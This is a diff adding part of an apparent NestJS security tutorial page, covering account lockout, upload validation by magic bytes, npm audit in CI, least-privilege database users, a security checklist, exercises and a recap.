+    });
+
+    res.status(status).json({
+      statusCode: status,
+      message,
+      timestamp: new Date().toISOString(),
+      path:      req.url,
+      // stack: never included — even in dev (use logs instead)
+    });
+  }
+}
+</code></pre>
+
+<hr />
+
+<h2>11. Account Lockout After Failed Login Attempts</h2>
+
+<p>Rate limiting (Section 5) stops brute-force from the network layer. Account lockout stops it at the application layer — even if an attacker bypasses the rate limit (VPN rotation, distributed IPs), repeated failures lock the account.</p>
+
+<pre><code class="language-typescript">// src/modules/auth/auth.service.ts — add lockout logic
+const MAX_FAILED_ATTEMPTS = 5;
+const LOCKOUT_DURATION_MS = 15 * 60 * 1000; // 15 minutes
+
+@Injectable()
+export class AuthService {
+  constructor(
+    private readonly usersService: UsersService,
+    private readonly jwtService:   JwtService,
+    private readonly cacheManager: Cache,      // Redis cache from Lesson 10
+  ) {}
+
+  async validateUser(email: string, password: string) {
+    const lockoutKey  = `lockout:${email}`;
+    const attemptsKey = `attempts:${email}`;
+
+    // Check if account is locked
+    const isLocked = await this.cacheManager.get(lockoutKey);
+    if (isLocked) {
+      throw new UnauthorizedException('Account temporarily locked. Try again in 15 minutes.');
+    }
+
+    const user = await this.usersService.findByEmailWithPassword(email);
+    if (!user) throw new UnauthorizedException('Invalid credentials');
+
+    const passwordMatch = await bcrypt.compare(password, user.password);
+
+    if (!passwordMatch) {
+      // Increment failure counter
+      const attempts = ((await this.cacheManager.get&lt;number&gt;(attemptsKey)) ?? 0) + 1;
+      await this.cacheManager.set(attemptsKey, attempts, 3_600_000); // reset after 1hr
+
+      if (attempts &gt;= MAX_FAILED_ATTEMPTS) {
+        await this.cacheManager.set(lockoutKey, true, LOCKOUT_DURATION_MS);
+        this.logger.warn(`Account locked after ${attempts} failed attempts: ${email}`);
+      }
+      throw new UnauthorizedException('Invalid credentials');
+    }
+
+    // Success — clear failure counter
+    await this.cacheManager.del(attemptsKey);
+    const { password: _pw, ...safeUser } = user;
+    return safeUser;
+  }
+}
+</code></pre>
+
+<hr />
+
+<h2>12. Securing File Uploads</h2>
+
+<p>If you implement file uploads (Advanced Lesson 9), validate both the declared MIME type AND the actual file signature (magic bytes):</p>
+
+<pre><code class="language-typescript">// src/common/pipes/file-validation.pipe.ts
+import { PipeTransform, Injectable, BadRequestException } from '@nestjs/common';
+import { Express } from 'express';
+
+const ALLOWED_MIME_TYPES = ['image/jpeg', 'image/png', 'image/webp'];
+const MAX_FILE_SIZE_BYTES = 5 * 1024 * 1024;  // 5 MB
+
+// Real file signatures (magic bytes) — first bytes of the file
+const MAGIC_BYTES: Record&lt;string, Buffer&gt; = {
+  'image/jpeg': Buffer.from([0xff, 0xd8, 0xff]),
+  'image/png':  Buffer.from([0x89, 0x50, 0x4e, 0x47]),
+  'image/webp': Buffer.from([0x52, 0x49, 0x46, 0x46]),
+};
+
+@Injectable()
+export class FileValidationPipe implements PipeTransform {
+  transform(file: Express.Multer.File) {
+    if (!file) throw new BadRequestException('File is required');
+
+    // Check declared MIME type
+    if (!ALLOWED_MIME_TYPES.includes(file.mimetype)) {
+      throw new BadRequestException(`File type not allowed: ${file.mimetype}`);
+    }
+
+    // Check actual file signature (prevents MIME-type spoofing)
+    const magic = MAGIC_BYTES[file.mimetype];
+    if (!file.buffer.slice(0, magic.length).equals(magic)) {
+      throw new BadRequestException('File content does not match declared type');
+    }
+
+    // Check size
+    if (file.size &gt; MAX_FILE_SIZE_BYTES) {
+      throw new BadRequestException(`File too large. Max: 5MB`);
+    }
+
+    return file;
+  }
+}
+</code></pre>
+
+<pre><code class="language-typescript">// Usage in controller
+@Post('avatar')
+@UseInterceptors(FileInterceptor('file'))
+uploadAvatar(
+  @UploadedFile(FileValidationPipe) file: Express.Multer.File,   // ← validated
+  @GetUser('id') userId: number,
+) {
+  return this.usersService.updateAvatar(userId, file);
+}
+</code></pre>
+
+<hr />
+
+<h2>13. Dependency Vulnerability Scanning</h2>
+
+<pre><code class="language-bash"># Run this before every deploy
+npm audit                        # lists known vulnerabilities
+npm audit --audit-level=high     # fail only on high/critical (use in CI)
+npm audit fix                    # auto-fix what's safe to fix
+
+# Check for outdated packages
+npm outdated
+
+# Interactive update tool
+npx npm-check-updates -u         # updates package.json to latest versions
+npm install                      # then install
+npm test                         # then verify nothing broke
+</code></pre>
+
+<p>Add this to your CI pipeline (GitHub Actions example):</p>
+<pre><code class="language-yaml"># .github/workflows/security.yml
+name: Security Audit
+on: [push, pull_request]
+jobs:
+  audit:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with: { node-version: 22 }
+      - run: npm ci
+      - run: npm audit --audit-level=high   # fails CI on high/critical CVEs
+</code></pre>
+
+<hr />
+
+<h2>14. Database Security</h2>
+
+<pre><code class="language-sql">-- Create a dedicated app user with minimal permissions
+-- Run this once on your production PostgreSQL server
+
+CREATE USER taskapp_user WITH PASSWORD 'very-strong-password';
+CREATE DATABASE taskmanager_prod OWNER taskapp_user;
+
+-- Grant only what the app needs
+GRANT CONNECT  ON DATABASE taskmanager_prod TO taskapp_user;
+GRANT USAGE    ON SCHEMA public             TO taskapp_user;
+GRANT SELECT, INSERT, UPDATE, DELETE
+  ON ALL TABLES IN SCHEMA public            TO taskapp_user;
+GRANT USAGE, SELECT
+  ON ALL SEQUENCES IN SCHEMA public         TO taskapp_user;
+
+-- The app user CANNOT:
+-- DROP tables, CREATE tables, alter schema — migrations use a separate admin user
+-- Access pg_catalog or other system tables
+</code></pre>
+
+<pre><code class="language-bash"># Two connection strings in production:
+# For the app (limited permissions):
+DATABASE_URL=postgresql://taskapp_user:password@db:5432/taskmanager_prod
+
+# For migrations only (admin permissions — run separately, not from app):
+DATABASE_MIGRATION_URL=postgresql://postgres:password@db:5432/taskmanager_prod
+</code></pre>
+
+<hr />
+
+<h2>15. Complete Security Checklist</h2>
+
+<ul class="checklist">
+  <li class="done">Helmet security headers applied (<code>app.use(helmet())</code>)</li>
+  <li class="done">CORS locked to known origins (not <code>*</code> in production)</li>
+  <li class="done">Request body size limited (100KB default)</li>
+  <li class="done">Rate limiting on all routes (ThrottlerGuard global)</li>
+  <li class="done">Strict rate limit on login (5/min) and register (3/min)</li>
+  <li class="done">Redis-backed throttle storage (works across instances)</li>
+  <li class="done">Passwords hashed with bcrypt, cost ≥ 12</li>
+  <li class="done">Password field excluded from all responses (select + @Exclude + DTO)</li>
+  <li class="done">JWT secret ≥ 32 random chars, different per environment</li>
+  <li class="done">Short-lived access tokens (15m) + refresh tokens (7d)</li>
+  <li class="done">Consistent error message for invalid credentials (no user enumeration)</li>
+  <li class="done">Account lockout after 5 failed logins (15-min lockout)</li>
+  <li class="done">Input sanitisation (Trim + Escape on all string fields)</li>
+  <li class="done">ValidationPipe whitelist:true + forbidNonWhitelisted:true</li>
+  <li class="done">Raw SQL uses tagged templates or bound parameters — no concatenation</li>
+  <li class="done">Stack traces hidden from API responses in production</li>
+  <li class="done">Swagger UI disabled in production</li>
+  <li class="done">File upload validates MIME type AND magic bytes</li>
+  <li class="done">DB user has minimal permissions (SELECT/INSERT/UPDATE/DELETE only)</li>
+  <li class="done">Secrets in .env, never committed to git</li>
+  <li class="done"><code>npm audit --audit-level=high</code> runs in CI</li>
+  <li class="done">HTTPS enforced (via reverse proxy / HSTS header)</li>
+  <li class="done">Response compression (reduces data in transit)</li>
+</ul>
+
+<hr />
+
+<h2>16. Your Exercise</h2>
+
+<ol>
+  <li>Install <code>helmet</code>, <code>@nestjs/throttler</code>, <code>@nest-lab/throttler-storage-redis</code>, <code>compression</code>, and <code>class-sanitizer</code>.</li>
+  <li>Replace your current <code>main.ts</code> with the hardened version from Section 3.</li>
+  <li>Add <code>ThrottlerModule</code> to <code>AppModule</code> with Redis storage. Apply strict limits to <code>/auth/login</code> (5/min) and <code>/auth/register</code> (3/min).</li>
+  <li>Create <code>UserEntity</code> with <code>@Exclude()</code> on the password field. Apply <code>ClassSerializerInterceptor</code> globally. Verify that <code>GET /users/me</code> no longer includes the password hash.</li>
+  <li>Add <code>@Trim()</code> and <code>@Escape()</code> to all string fields in <code>CreateTaskDto</code> and <code>UpdateTaskDto</code>. Create the <code>SanitizeValidationPipe</code> and register it globally.</li>
+  <li>Add the refresh token pattern to <code>AuthService</code> and a new <code>POST /auth/refresh</code> route.</li>
+  <li>Add account lockout logic using the Redis cache. Test it: try 6 wrong passwords in a row — the 6th should return a locked message.</li>
+  <li>Run <code>npm audit</code> and fix any high/critical vulnerabilities.</li>
+  <li>Open your API in a browser and inspect the response headers — confirm Helmet headers are present.</li>
+  <li><em>Bonus:</em> create a dedicated DB user with minimal permissions and update your <code>DATABASE_URL</code> to use it.</li>
+</ol>
+
+<hr />
+
+<h2>17. Recap</h2>
+
+<ul>
+  <li><strong>Helmet</strong> adds 14 security headers in one line — removes the Express fingerprint, adds CSP, HSTS, clickjacking protection.</li>
+  <li><strong>CORS</strong> should restrict to known origins in production — never <code>*</code> for an authenticated API.</li>
+  <li><strong>Rate limiting</strong> on auth endpoints prevents brute-force. Use Redis storage so limits work across multiple app instances.</li>
+  <li>Strip passwords at three layers: query-time <code>select</code>, <code>@Exclude()</code> with <code>ClassSerializerInterceptor</code>, and explicit response DTOs.</li>
+  <li>Sanitise all string inputs with <code>@Trim()</code> + <code>@Escape()</code> to prevent stored XSS.</li>
+  <li>Prisma's parameterised queries prevent SQL injection for all standard methods. Only <code>$queryRawUnsafe</code> with concatenation is dangerous — never do it.</li>
+  <li>Short-lived access tokens (15m) + refresh tokens (7d) limit the blast radius of a stolen token.</li>
+  <li>Account lockout after N failed attempts closes the gap that rate-limit bypass leaves.</li>
+  <li>Never expose stack traces or raw Prisma errors to clients — log them server-side and return safe messages.</li>
+  <li>Run <code>npm audit</code> in CI — catches known CVEs in your dependencies before they reach production.</li>
+</ul>
+
+</body></html>
